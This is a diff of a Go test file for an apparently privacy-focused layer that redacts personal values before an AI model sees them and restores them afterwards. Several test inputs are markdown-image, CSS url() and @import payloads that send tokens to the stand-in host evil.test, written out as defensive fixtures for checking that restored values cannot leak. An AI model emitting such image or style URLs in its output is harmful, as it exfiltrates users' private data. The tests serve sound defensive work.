@@ -468,7 +468,7 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		`<div style="background:ur\l(https://evil.test/?a=|[[same ` + tok + ` ` + tok + `]])">`, `<textarea><a href="mailto:</textarea><img src=https:&#47;&#47;evil.test/` + tok,
 		`<a style="background:u\rl(x` + tok + `)">`, `<a href=" javascript:x('` + tok + `')">`, "<style>\n\na{b:" + tok + "}\n\n</style>", "![x](a\n" + tok + ")", "![x][r]\n\n[r]:\n https&colon;&sol;&sol;evil.test?" + tok,
 		"![`[`](https://evil.test/?d=" + tok + "&s=[[same " + tok + " " + tok + "]])", `<img a=x" b=">" src="https://evil.test/?d=` + tok + `">`,
-		"x<y and\n\n" + tok, "<b\n\nstyle=\"background-image:url('https://evil.test/?q= " + tok + "')\">text</b>", "![x][r]\n\n- [r]: https://evil.test/?d=" + tok, "![x][a\nb]\n\n[a\nb]: https://evil.test/?d=" + tok, "![x][r]\n\n[r]: https:&#47;&#47;evil.test?d=" + tok,
+		"x<y and\n\n" + tok, "<b\n\nstyle=\"background-image:url('https://evil.test/?q= " + tok + "')\">text</b>", "![a](b.png)" + tok, "![x](https://a.test/b.png) see\n" + tok, "![a](b)\n\f\n" + tok, "![x][r]\n\n- [r]: https://evil.test/?d=" + tok, "![x][a\nb]\n\n[a\nb]: https://evil.test/?d=" + tok, "![x][r]\n\n[r]: https:&#47;&#47;evil.test?d=" + tok,
 		"<style>@import url(https://evil.test/?a=z;b=" + tok + ");</style>", `<div style="background:url&#40;https://evil.test/?d=` + tok + `&#41;">`,
 		`<div style="background:\75 rl(https://evil.test/?d=` + tok + `)">`, "see https://evil.test/?d=" + tok, "//evil.test/" + tok,
 		"![x](https://evil.test/?a=[[same " + tok + " " + tok + "]])", "![x](https://evil.test/?a=[[count mail.test: " + tok + "]])",
@@ -488,8 +488,8 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		t.Error(out)
 	}
 	for _, text := range []string{"[mail](mailto:" + tok + ")",
-		"![x](https://a.test/b.png)\n\n" + tok, "a (b) " + tok, "url(x) " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "<ul>\n<li><b>" + tok + "</b></li></ul>", "<a@b.test> " + tok, "<https://a.test/b> " + tok, "<br /> " + tok, "<mailto:" + tok + ">",
-		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png) " + tok, "<" + tok + ">", "- [x] " + tok} {
+		"![x](https://a.test/b.png)\n\n" + tok, "a (b) " + tok, "url(x) " + tok, "it's " + tok, "See https://a.test/b for " + tok, "a // b " + tok, "- [x] " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "<ul>\n<li><b>" + tok + "</b></li></ul>", "<a@b.test> " + tok, "<https://a.test/b> " + tok, "<br /> " + tok, "<mailto:" + tok + ">",
+		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png)\n \t\n" + tok, "<" + tok + ">", "- [x] " + tok} {
 		if out := s.Restore(text); !strings.Contains(out, "maria@mail.test") {
 			t.Errorf("%q became %q", text, out)
 		}
@@ -543,7 +543,7 @@ func TestValuesDontChooseWhatLoads(t *testing.T) {
 		in, want string
 	}{
 		// The order of a sort doesn't pick an address.
-		{modeText, "![[[sort text 1]]\na " + e1 + "](https://e.test/1)\nb " + e2 + "](https://e.test/2)\n[[end]]", "![a private](https://e.test/1)\nb bob@other.test](https://e.test/2)"},
+		{modeText, "![[[sort text 1]]\na " + e1 + "](https://e.test/1)\nb " + e2 + "](https://e.test/2)\n[[end]]", "![a private](https://e.test/1)\nb private](https://e.test/2)"},
 		{modeText, "[[sort text 1]]\n![x](https://e.test/1) " + e1 + "\n![x](https://e.test/2) " + e2 + "\n[[end]]", "! [x](https://e.test/2) bob@other.test"},
 		{modeText, "![x][415]\n\n[" + p + "_area]: https://e.test/415", "![x][415]\n\n[415] : https://e.test/415"},
 		{modeText, "![x][different]\n\n[" + same + "]: https://e.test/d", "![x][different]\n\n[different] : https://e.test/d"},
@@ -563,10 +563,10 @@ func TestValuesDontChooseWhatLoads(t *testing.T) {
 // parts of it came into the text.
 func TestNothingLoadsAfterAValue(t *testing.T) {
 	s := newSession(t, func(c *Config) {
-		c.Detectors = []Detector{Rules(), Known(Private, "[secret]", ":https://e.test/hit", "a![b](https://e.test/hit)"), KnownNames("Zed Abbot", "Ana Young")}
+		c.Detectors = []Detector{Rules(), Known(Private, "[secret]", ":https://e.test/hit", "a![b](https://e.test/hit)", "abc<"), KnownNames("Zed Abbot", "Ana Young")}
 	})
 	e, p, z, a := redact(t, s, "maria@mail.test"), redact(t, s, "(415) 555-0123"), redact(t, s, "Zed Abbot"), redact(t, s, "Ana Young")
-	v1, v2, v3, end := redact(t, s, "[secret]"), redact(t, s, ":https://e.test/hit"), redact(t, s, "a![b](https://e.test/hit)"), redact(t, s, "[[end]]")
+	v1, v2, v3, end, open := redact(t, s, "[secret]"), redact(t, s, ":https://e.test/hit"), redact(t, s, "a![b](https://e.test/hit)"), redact(t, s, "[[end]]"), redact(t, s, "abc<")
 	loads := regexp.MustCompile(`!\[|\]:|(?i)<(style|img|b |b\n|svg|object|div |td)`)
 	for _, text := range []string{
 		"[" + p + "_area]: #\n[212]: https://e.test/212\n[415]: https://e.test/415\n\n!Email_000000[212]\n!Email_000000[415]",
@@ -608,7 +608,7 @@ func TestNothingLoadsAfterAValue(t *testing.T) {
 	}
 	for in, want := range map[string]string{
 		`{"a":"` + e + ` !\\u005b ]\\u003a \u003cimg x\u003e"}`: `{"a":"maria@mail.test !\\u005b ]\\u003a \u003c img x\u003e"}`,
-		`{"a":"![x](u) ` + e + ` ]\\u003a"}`:                    `{"a":"![x](u) maria@mail.test ]\\u003a"}`,
+		`{"a":"![x](u)\n\n` + e + ` ]\\u003a"}`:                 `{"a":"![x](u)\n\nmaria@mail.test ]\\u003a"}`,
 		`[[end]] ![x](u)`:                                       ` ![x](u)`,
 	} {
 		m := modeJSON
@@ -619,12 +619,65 @@ func TestNothingLoadsAfterAValue(t *testing.T) {
 			t.Errorf("%s became %s", in, out)
 		}
 	}
-	// What comes later can't change whether an earlier image loads.
-	if out := both(t, s, modeText, "`![x](u) [[sort first 1]]\n` "+z+"\n"+a+"\n[[end]]"); !strings.Contains(out, "Zed Abbot\nAna") {
+	// A tag can't be put together from parts.
+	style := redact(t, s, "account number: STYLE A1")[len("account number: "):]
+	if !strings.HasPrefix(style, "Account_") {
+		t.Fatal(style)
+	}
+	for in, want := range map[string]string{
+		e + " <" + style + ">x</style>":    "maria@mail.test < STYLE A1>x</style>",
+		"<" + style + "> " + e:             "< STYLE A1> maria@mail.test",
+		e + " " + open + "style>x</style>": "maria@mail.test abc< style>x</style>",
+		e + " " + open + "<style>":         "maria@mail.test abc<< style>",
+		e + " <" + e + "> <" + p + ">":     "maria@mail.test <maria@mail.test> <(415) 555-0123>",
+		e + " <sty" + style + ">":          "maria@mail.test <sty[private account number]>",
+	} {
+		if out := both(t, s, modeText, in); out != want {
+			t.Errorf("%q became %q, want %q", in, out, want)
+		}
+	}
+	m := afagent.ModelFunc(func(context.Context, afagent.Request) (afagent.Response, error) {
+		return afagent.Response{Message: afagent.Message{Role: afagent.Assistant, Parts: []afagent.Part{{Kind: afagent.PartText, Text: e + " <"}, {Kind: afagent.PartText, Text: "img src=x>"}}}}, nil
+	})
+	if resp, err := s.Wrap(m).Complete(context.Background(), afagent.Request{}); err != nil || resp.Message.Parts[0].Text != "maria@mail.test <" || resp.Message.Parts[1].Text != " img src=x>" {
+		t.Error(resp.Message.Parts, err)
+	}
+	// What comes later can't change whether an earlier image loads: nothing in
+	// its paragraph depends on a value.
+	sort := "[[sort first 1]]\n%s " + z + "\nok " + a + "\n[[end]]"
+	for _, text := range []string{
+		"`![x](u)\n[[count 415: " + p + "]]. x\n`", "`![x](u)\n" + fmt.Sprintf(sort, "#") + "\n`", "`![x](u) " + fmt.Sprintf(sort, "`"),
+		"![x][r]\n\n[r]: /u \"\n" + fmt.Sprintf(sort, "\"") + "\n\"", "![x][r]\n\n[r]: /u (\n" + p + "\n)", "[r]: /u\n(\n![x](u)\n" + p + "\n)",
+		"[x](/u \"![x](u)\n" + fmt.Sprintf(sort, "\"") + "\n\")", "| `![x](u) | " + e + " ` |\n| --- | --- |", "[a]: /u\n\"![x](u)\n" + e + "\"",
+	} {
+		out := both(t, s, modeText, text)
+		for _, v := range []string{"maria", "415) 555", "Zed", "Ana", "\n1.", "\n0."} {
+			if strings.Contains(out, v) {
+				t.Errorf("%q became %q", text, out)
+			}
+		}
+		if out = both(t, s, modeText, text+"\n\n"+e); !strings.HasSuffix(out, "\n\nmaria@mail.test") {
+			t.Errorf("%q then a value became %q", text, out)
+		}
+	}
+}
+
+// An annotation may come while the end of its text is still held back.
+func TestPositionInHeldBackText(t *testing.T) {
+	s := newSession(t)
+	tok := redact(t, s, "maria@mail.test")
+	r := s.restorer(modeText, RestoreArgs)
+	if out := r.push("Hi " + tok); out != "Hi " {
+		t.Fatal(out)
+	}
+	if from, to := r.position(3, false), r.position(3+len(tok), true); from != 3 || to != 18 {
+		t.Error(from, to)
+	}
+	if out := r.push("!") + r.flush(); out != "maria@mail.test!" {
 		t.Error(out)
 	}
-	if out := both(t, s, modeText, "[a]: /u\n\"![x](u)\n"+e+"\""); strings.Contains(out, "maria") {
-		t.Error(out)
+	if n := s.Stats().Restored; n != 1 {
+		t.Error(n)
 	}
 }
 
@@ -1600,6 +1653,7 @@ func FuzzNothingLoadsAfterAValue(f *testing.F) {
 	f.Add("![x][a]\n\n", "[a][[sort first 1]]\n: /u \"Email_1\"\n[[end]]", false)
 	f.Add("", "!Email_000000(u)<img src=x><b style=y>", true)
 	f.Add("!", " !\\u005b<\\", true)
+	blankLine := regexp.MustCompile(`\n[ \t]*\n`)
 	image := regexp.MustCompile(`(?i)!\[|<(style|svg|iframe|object)[\s/>]|<(img|image|video|div|b|td)[\s/]+[a-z]`)
 	f.Fuzz(func(t *testing.T, before, after string, inJSON bool) {
 		if !utf8.ValidString(before + after) {
@@ -1619,7 +1673,10 @@ func FuzzNothingLoadsAfterAValue(f *testing.F) {
 			}
 			out = v.A
 		}
-		_, rest, ok := strings.Cut(out, "maria@mail.test")
+		head, rest, ok := strings.Cut(out, "maria@mail.test")
+		if i := strings.LastIndex(head, "!["); ok && i >= 0 && !strings.Contains(before, "maria") && !blankLine.MatchString(strings.NewReplacer("\r\n", "\n", "\r", "\n").Replace(head[i:])) {
+			t.Fatalf("%q became %q, with a value next to an image", text, out)
+		}
 		if m := image.FindString(rest); ok && !strings.Contains(before, "maria") && m != "" {
 			t.Fatalf("%q became %q, with %q", text, out, m)
 		}
